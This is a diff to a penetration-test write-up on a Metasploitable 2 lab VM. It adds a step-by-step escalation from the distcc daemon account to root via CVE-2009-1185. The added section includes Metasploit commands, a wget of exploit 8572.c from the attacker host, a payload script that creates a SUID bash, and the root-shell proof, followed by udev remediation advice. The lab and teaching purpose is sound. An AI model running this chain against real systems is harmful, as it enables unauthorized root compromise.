@@ -236,11 +236,169 @@ Several viable local privilege escalation paths were identified, including:
 [+] exploit/linux/local/su_login
 ```
 
-`exploit/unix/local/setuid_nmap` was selected as the lowest-risk option — a setuid misconfiguration rather than a kernel-level exploit:
+`exploit/unix/local/setuid_nmap` was identified as the lowest-risk candidate — a setuid misconfiguration rather than a kernel-level exploit:
 
 ![setuid_nmap module loaded](images/17-setuid-nmap-module-loaded.png)
 
-> **Note:** this escalation step was still in progress at the time of writing. This section will be updated with the final root-shell proof once completed.
+In the end, escalation was completed through a different path below: the kernel's age (2.6.24-16, from 2008) made the **udev netlink local privilege escalation (CVE-2009-1185)** a stronger candidate, since it doesn't depend on a setuid misconfiguration the administrator could simply remove.
+
+### Privilege Escalation — Attempt #1: Metasploit's `udev_netlink` module (failed)
+
+```
+msf exploit(distcc_exec) > use exploit/linux/local/udev_netlink
+msf exploit(linux/local/udev_netlink) > set SESSION 2
+msf exploit(linux/local/udev_netlink) > run
+```
+
+![First run before the netlink PID is set](images/18-udev-module-first-attempt.png)
+![Module options: NetlinkPID and SESSION](images/19-udev-module-options.png)
+
+```
+[*] Attempting to autodetect netlink pid...
+[*] Meterpreter session, using get_processes to find netlink pid
+[*] udev pid: 2793
+[+] Found netlink pid: 2792
+[-] Exploit failed: NoMethodError undefined method `length' for nil
+[*] Exploit completed, but no session was created.
+```
+
+![Module autodetects the PID but fails with a Ruby error](images/20-udev-module-autodetect-fail.png)
+
+Manually setting the PID produced the exact same internal error:
+
+```
+msf exploit(linux/local/udev_netlink) > set NetlinkPID 2792
+msf exploit(linux/local/udev_netlink) > run
+[+] Found netlink pid: 2792
+[-] Exploit failed: NoMethodError undefined method `length' for nil
+```
+
+![Manually setting NetlinkPID still fails the same way](images/21-udev-module-manual-pid-fail.png)
+
+The bundled module breaks with a `NoMethodError` internally regardless of whether the PID is autodetected or set by hand — likely a payload-generation bug in this Metasploit build against this target.
+
+### Privilege Escalation — Attempt #2: manual exploit (successful)
+
+With the Metasploit module unusable, the standalone proof-of-concept exploit was pulled directly via `searchsploit`:
+
+```
+msf exploit(linux/local/udev_netlink) > searchsploit udev
+```
+
+![searchsploit udev results listing](images/22-searchsploit-udev-list.png)
+
+```
+Linux Kernel 2.6 (Gentoo / Ubuntu 8.10/9.04) UDEV < 1.4.1 - Local Privilege Escalation (2)  | linux/local/8572.c
+Codes: OSVDB-53810, CVE-2009-1185
+```
+
+```
+msf exploit(distcc_exec) > searchsploit -m linux/local/8572.c
+Copied to: /home/maro/matasploitable2/8572.c
+```
+
+![Copying 8572.c locally with searchsploit -m](images/23-searchsploit-copy-8572.png)
+
+Exploit usage notes from the source:
+
+```
+/*
+ * cve-2009-1185.c — udev < 141 Local Privilege Escalation Exploit
+ *
+ * udev before 1.4.1 does not verify whether a NETLINK message originates
+ * from kernel space, which allows local users to gain privileges by
+ * sending a NETLINK message from user space.
+ *
+ * Usage: pass the PID of the udevd netlink socket (listed in
+ * /proc/net/netlink, usually the udevd PID minus 1) as argv[1].
+ * The exploit executes /tmp/run as root, so throw whatever payload
+ * you want in there.
+ */
+```
+
+![8572.c source header and usage instructions](images/24-8572-c-source-header.png)
+
+**Staging the root payload.** Since the exploit runs `/tmp/run` as root, a payload script was written first from the existing distcc command shell — it copies `bash` to `/tmp/rootbash` and sets the SUID bit:
+
+```
+msf exploit(distcc_exec) > sessions -i 1
+
+echo '#!/bin/sh' > /tmp/run
+echo 'cp /bin/bash /tmp/rootbash' >> /tmp/run
+echo 'chmod +xs /tmp/rootbash' >> /tmp/run
+chmod +x /tmp/run
+```
+
+![Session list and the payload script being written](images/25-sessions-list-use-fail.png)
+![Writing the /tmp/run payload script](images/26-payload-script-written.png)
+
+```
+cat /tmp/run
+#!/bin/sh
+cp /bin/bash /tmp/rootbash
+chmod +xs /tmp/rootbash
+ls -la /tmp/run
+-rwxr-xr-x 1 daemon daemon 61 Dec 31 13:04 /tmp/run
+```
+
+![Confirming the payload script content and permissions](images/27-cat-tmp-run-script.png)
+
+**Transferring and compiling the exploit on the target**, using an HTTP server hosted on the attacker box:
+
+```
+cd /tmp
+wget http://192.168.242.128:8000/8572.c
+--13:10:18--  http://192.168.242.128:8000/8572.c
+200 OK
+13:10:18 (852.00 MB/s) - `8572.c' saved [2757/2757]
+```
+
+![wget pulling 8572.c on the target](images/28-wget-8572-c-target.png)
+![Full session output, gcc/wget checks through download](images/29-wget-full-session.png)
+
+```
+gcc 8572.c -o 8572
+8572.c:110:28: warning: no newline at end of file
+```
+
+![Compiling 8572.c with gcc on the target](images/30-gcc-compile-8572.png)
+
+**Identifying the correct netlink PID.** The exploit expects the udevd netlink socket PID — typically the udevd process PID minus 1:
+
+```
+ps aux | grep udevd
+root   2793  0.0  0.1  2092  636 ?  S<s  12:10  0:00 /sbin/udevd --daemon
+```
+
+![ps aux showing udevd running as root, PID 2793](images/31-rootbash-payload-script.png)
+![Wider view confirming the udevd PID](images/32-ps-aux-udevd-pid.png)
+
+So the correct argument is **2792** (2793 − 1). An initial run against the daemon's own PID (2793) produced no payload; running against 2792 succeeded:
+
+```
+./8572 2792
+ls -la /tmp/rootbash
+-rwsr-sr-x 1 root root 701808 Dec 31 13:21 /tmp/rootbash
+```
+
+![Exploit run with the correct PID, rootbash created with SUID](images/33-rootbash-created-suid.png)
+![Full terminal output through successful rootbash creation](images/34-exploit-run-pid-2792.png)
+
+The `s` bits in `-rwsr-sr-x`, owned by `root:root`, confirm SUID/SGID are set.
+
+**Root shell:**
+
+```
+/tmp/rootbash -p
+whoami
+root
+id
+uid=1(daemon) gid=1(daemon) euid=0(root) egid=0(root) groups=1(daemon)
+```
+
+![whoami root, id showing euid=0(root)](images/35-root-whoami-id-final.png)
+
+Effective UID/GID are `0 (root)` — full root access achieved via distcc → udev netlink, even though the real UID stays `daemon` (expected for a SUID shell invoked with `-p`, which preserves privileges rather than dropping them).
 
 ---
 
@@ -252,7 +410,7 @@ Several viable local privilege escalation paths were identified, including:
 | 2 | SSH Weak Credentials + sudo misconfig | 22 | User → Root |
 | 3 | Samba usermap_script | 139/445 | Root (direct) |
 | 4 | UnrealIRCd Backdoor | 6667 | Root (direct) |
-| 5 | distcc Command Execution | 3632 | daemon user; escalation via setuid_nmap in progress |
+| 5 | distcc Command Execution + udev netlink privesc | 3632 | daemon → root (CVE-2009-1185) |
 
 ## Takeaways
 
@@ -261,6 +419,8 @@ Several viable local privilege escalation paths were identified, including:
 - An unrestricted `(ALL) ALL` sudo grant turns any credential compromise into full root compromise — least privilege matters even on "throwaway" accounts.
 - A plain command shell can't run Metasploit's post-exploitation modules; upgrading to Meterpreter (`sessions -u`) unlocks tools like `local_exploit_suggester` that would otherwise require manual kernel-version research.
 - Patching and credential hygiene alone would have blocked four of the five paths to compromise on this host.
+- A framework module failing (as `exploit/linux/local/udev_netlink` did here, with an internal `NoMethodError`) doesn't mean a target isn't vulnerable — the raw exploit-db proof-of-concept (`8572.c`) worked without issue once compiled locally. Keeping a manual fallback path is worth it when a module misbehaves.
+- The udevd netlink PID is **not** the daemon's own PID — it's PID − 1, a common point of confusion when running this class of exploit.
 
 ## Remediation Recommendations
 
@@ -270,5 +430,6 @@ Several viable local privilege escalation paths were identified, including:
 - **Samba:** Upgrade to a patched version; disable `username map script` unless strictly required.
 - **UnrealIRCd:** Upgrade to a current release from the official, verified source; verify checksums post-download.
 - **distcc:** Never expose the daemon to untrusted networks; bind to localhost/trusted network only and enable its access controls.
+- **udev:** Upgrade to udev >= 1.4.1, which verifies that NETLINK messages originate from kernel space before acting on them.
 - **General:** Apply all OS/kernel updates (2.6.24 carries unpatched local privesc vulnerabilities, e.g. CVE-2009-1185); remove setuid bits from binaries (e.g. `nmap`) that don't need them.
 - **Network-level:** Restrict access to all identified services to trusted hosts only; this VM should never be exposed to an untrusted or production network.
